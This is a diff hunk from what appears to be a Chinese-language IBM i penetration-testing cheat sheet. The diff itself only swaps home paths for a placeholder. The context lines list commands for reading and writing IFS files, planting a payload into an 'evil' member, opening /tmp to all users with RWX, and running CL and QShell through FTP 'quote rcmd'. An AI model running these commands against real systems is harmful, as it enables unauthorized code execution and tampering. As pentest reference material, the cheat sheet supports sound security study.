@@ -236,7 +236,7 @@ SELECT AUTHORIZATION_NAME, OBJECT_NAME, OBJECT_TYPE, PRIVILEGE_TYPE
 ## 13. IFS 文件读写与 WRKLNK 浏览
 ```
 WRKLNK '/'; WRKLNK OBJ('/home'); WRKLNK OBJ('/QIBM/UserData')
-DSPF '/home/user/.profile'; EDTF '/home/user/script.sh'
+DSPF '<WORKDIR>/.profile'; EDTF '<WORKDIR>/script.sh'
 CPYTOSTMF FROMMBR('/qsys.lib/qgpl.lib/x.file/x.mbr') TOSTMF('/tmp/x') STMFOPT(*REPLACE)
 CPYFRMSTMF FROMSTMF('/tmp/payload') TOMBR('/qsys.lib/qgpl.lib/evil.file/e.mbr') MBROPT(*REPLACE)
 CHGAUT OBJ('/tmp') USER(ALL) DTAAUT(*RWX)
@@ -247,7 +247,7 @@ FTP 侧（IBM i 的 FTP 支持 `QUOTE RCMD`，用 FTP 凭据跑 CL）：
 quote rcmd ADDLIBLE QSYS
 quote rcmd CALL PGM(QSYS/QCMDEXC) PARM('CPYF FROMFILE(QGPL/QA) TOFILE(QTEMP/QB)' 55)
 quote rcmd STRQSH CMD('/QOpenSys/usr/bin/id')
-get /home/user/.profile
+get <WORKDIR>/.profile
 put payload /tmp/payload
 ```
 
